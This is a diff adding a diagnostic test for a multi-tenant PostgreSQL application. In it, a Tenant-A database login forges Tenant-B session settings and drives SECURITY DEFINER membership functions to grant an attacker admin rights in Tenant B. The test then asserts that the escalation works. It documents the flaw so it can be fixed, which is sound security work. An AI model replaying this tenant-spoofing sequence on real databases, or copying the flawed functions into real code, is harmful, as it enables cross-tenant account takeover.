@@ -1,0 +1,188 @@
+/**
+ * LOT-SEC-MEMBER-GUC-CHAR-001 — diagnostic only.
+ *
+ * Applies the COMPLETE migration directory on a fresh real PostgreSQL
+ * database, then connects as a real per-tenant LOGIN provisioned through
+ * V4/V25/V31. It characterizes whether a Tenant-A database principal can
+ * forge Tenant-B GUCs and invoke V18/V23 SECURITY DEFINER membership
+ * functions after V32 changed direct table RLS to session_user identity.
+ *
+ * A passing assertion intentionally records the unsafe behavior. It is
+ * NOT a security acceptance test and must be inverted after a reviewed fix.
+ */
+import { test } from "node:test";
+import assert from "node:assert/strict";
+import pg from "pg";
+import { randomBytes, randomUUID } from "node:crypto";
+import { readdirSync, readFileSync } from "node:fs";
+import { dirname, join } from "node:path";
+import { fileURLToPath } from "node:url";
+
+const HERE = dirname(fileURLToPath(import.meta.url));
+const MIGRATIONS_DIR = join(HERE, "..", "..", "db", "migrations");
+const MIG = (name: string) => readFileSync(join(MIGRATIONS_DIR, name), "utf8");
+const MIGRATIONS = readdirSync(MIGRATIONS_DIR)
+  .filter((name) => /^V\d+__.*\.sql$/.test(name))
+  .sort((a, b) => Number(a.slice(1, a.indexOf("__"))) - Number(b.slice(1, b.indexOf("__"))));
+
+const PB_HOST = process.env.PB_REAL_SOCKET || "/workspace/pgdata/lottorito-pg";
+const ADMIN: pg.ClientConfig = { host: PB_HOST, user: "postgres", database: "postgres" };
+const PRODUCT = "affiliate_agent";
+
+test("MEM-GUC-01 CHARACTERIZATION: Tenant-A LOGIN can use forged Tenant-B GUCs to grant a Tenant-B admin through SECURITY DEFINER membership functions", { timeout: 90000 }, async () => {
+  const tenantA = randomUUID();
+  const tenantB = randomUUID();
+  const dbName = "mbg_" + Date.now() + "_" + randomUUID().replace(/-/g, "").slice(0, 8);
+  const adminB1 = "mbg-admin-1-" + randomUUID() + "@example.test";
+  const adminB2 = "mbg-admin-2-" + randomUUID() + "@example.test";
+  const attacker = "mbg-attacker-" + randomUUID() + "@example.test";
+  const passwordA = randomBytes(32).toString("base64url");
+  let roleA: string | undefined;
+  let roleB: string | undefined;
+  let management: pg.Client | undefined;
+  let tenantClient: pg.Client | undefined;
+
+  const root = new pg.Client(ADMIN);
+  await root.connect();
+  try {
+    await root.query('CREATE DATABASE "' + dbName + '"');
+  } finally {
+    await root.end();
+  }
+
+  try {
+    management = new pg.Client({ ...ADMIN, database: dbName });
+    await management.connect();
+    await management.query("CREATE SCHEMA IF NOT EXISTS platform; CREATE SCHEMA IF NOT EXISTS app_data;");
+    for (const migration of MIGRATIONS) {
+      await management.query(MIG(migration));
+    }
+
+    await management.query(
+      "INSERT INTO platform.tenants (id, legal_name) VALUES ($1, $2), ($3, $4)",
+      [tenantA, "MEM-GUC Tenant A", tenantB, "MEM-GUC Tenant B"],
+    );
+
+    roleA = String((await management.query(
+      "SELECT private_creds.provision_tenant_role($1, $2) AS role", [tenantA, PRODUCT],
+    )).rows[0].role);
+    roleB = String((await management.query(
+      "SELECT private_creds.provision_tenant_role($1, $2) AS role", [tenantB, PRODUCT],
+    )).rows[0].role);
+
+    await management.query(
+      "SELECT private_creds.issue_tenant_credential($1, $2, $3)",
+      [tenantA, PRODUCT, passwordA],
+    );
+
+    // Two active Tenant-B admins make it possible to complete the normal
+    // maker-checker lifecycle while every DB call authenticates as Tenant A.
+    await management.query(
+      "INSERT INTO public.tenant_member_roles " +
+      "(tenant_id, product_id, subject, role, status, granted_by) " +
+      "VALUES ($1, $2, $3, 'admin', 'active', 'bootstrap'), " +
+      "($1, $2, $4, 'admin', 'active', 'bootstrap')",
+      [tenantB, PRODUCT, adminB1, adminB2],
+    );
+
+    // A row proves that V32 blocks direct cross-tenant table reads for A.
+    const preexistingChange = randomUUID();
+    await management.query(
+      "INSERT INTO public.tenant_member_changes " +
+      "(tenant_id, product_id, change_id, target_subject, action, role, proposed_by, status) " +
+      "VALUES ($1, $2, $3, $4, 'grant', 'operator', $5, 'proposed')",
+      [tenantB, PRODUCT, preexistingChange, "existing-" + attacker, adminB1],
+    );
+
+    // CI uses TCP + trust authentication, so this is a real non-superuser
+    // LOGIN connection. Local Unix-socket runs use SET SESSION AUTHORIZATION
+    // only as a diagnostic fallback; the CI matrix is the authoritative login path.
+    const actualLogin = !String(PB_HOST).startsWith("/");
+    tenantClient = new pg.Client({
+      ...ADMIN,
+      database: dbName,
+      ...(actualLogin ? { user: roleA, password: passwordA } : {}),
+      application_name: "mem_guc_tenant_a_spoof",
+    });
+    await tenantClient.connect();
+    if (!actualLogin) await tenantClient.query('SET SESSION AUTHORIZATION "' + roleA + '"');
+
+    const authenticated = await tenantClient.query(
+      "SELECT session_user, current_user, private_creds.resolve_tenant_id() AS authenticated_tenant",
+    );
+    assert.equal(authenticated.rows[0].session_user, roleA);
+    assert.equal(authenticated.rows[0].current_user, roleA);
+    assert.equal(authenticated.rows[0].authenticated_tenant, tenantA);
+
+    await tenantClient.query("BEGIN");
+    await tenantClient.query(
+      "SELECT set_config('app.tenant_id', $1, true), set_config('app.product_id', $2, true)",
+      [tenantB, PRODUCT],
+    );
+
+    // Direct table SELECT is session_user-scoped after V32 and must not
+    // reveal Tenant-B's pre-existing change to Tenant-A.
+    const direct = await tenantClient.query(
+      "SELECT change_id FROM public.tenant_member_changes WHERE tenant_id = $1",
+      [tenantB],
+    );
+    assert.equal(direct.rows.length, 0, "V32 direct RLS must hide Tenant-B rows from Tenant-A");
+
+    const stillA = await tenantClient.query(
+      "SELECT session_user, private_creds.resolve_tenant_id() AS authenticated_tenant",
+    );
+    assert.equal(stillA.rows[0].session_user, roleA);
+    assert.equal(stillA.rows[0].authenticated_tenant, tenantA);
+
+    // Characterization sequence: all three SECURITY DEFINER functions are
+    // callable by the V31-provisioned Tenant-A role. Their Actor parameters
+    // are claimed Tenant-B admins; their definer-owned RLS checks use GUC B.
+    const proposed = await tenantClient.query(
+      "SELECT private.propose_member_change($1, 'grant', 'admin', $2) AS change_id",
+      [attacker, adminB1],
+    );
+    const changeId = String(proposed.rows[0].change_id);
+
+    await tenantClient.query(
+      "SELECT private.approve_member_change($1, $2, 60)",
+      [changeId, adminB2],
+    );
+    await tenantClient.query(
+      "SELECT private.apply_member_change($1, $2)",
+      [changeId, adminB1],
+    );
+    await tenantClient.query("COMMIT");
+
+    const resultingMembership = await management.query(
+      "SELECT status FROM public.tenant_member_roles " +
+      "WHERE tenant_id = $1 AND product_id = $2 AND subject = $3 AND role = 'admin'",
+      [tenantB, PRODUCT, attacker],
+    );
+    assert.equal(
+      resultingMembership.rows[0]?.status,
+      "active",
+      "CHARACTERIZATION: Tenant-A LOGIN has created an active Tenant-B admin",
+    );
+
+    const audit = await management.query(
+      "SELECT event, actor, detail->>'session_user' AS session_user " +
+      "FROM public.membership_change_audit " +
+      "WHERE tenant_id = $1 AND product_id = $2 AND change_id = $3 " +
+      "ORDER BY occurred_at, event",
+      [tenantB, PRODUCT, changeId],
+    );
+    assert.deepEqual(audit.rows.map((row) => row.event), ["proposed", "approved", "consumed"]);
+    assert.ok(audit.rows.every((row) => row.session_user === roleA),
+      "audit should expose the mismatch: authenticated Tenant A vs claimed Tenant-B actors");
+    assert.deepEqual(audit.rows.map((row) => row.actor), [adminB1, adminB2, adminB1]);
+  } finally {
+    if (tenantClient) await tenantClient.end().catch(() => {});
+    if (management) await management.end().catch(() => {});
+    const cleanup = new pg.Client(ADMIN);
+    await cleanup.connect();
+    await cleanup.query('DROP DATABASE IF EXISTS "' + dbName + '" WITH (FORCE)').catch(() => {});
+    if (roleA) await cleanup.query('DROP ROLE IF EXISTS "' + roleA + '"').catch(() => {});
+    if (roleB) await cleanup.query('DROP ROLE IF EXISTS "' + roleB + '"').catch(() => {});
+    await cleanup.end();
+  }
+});
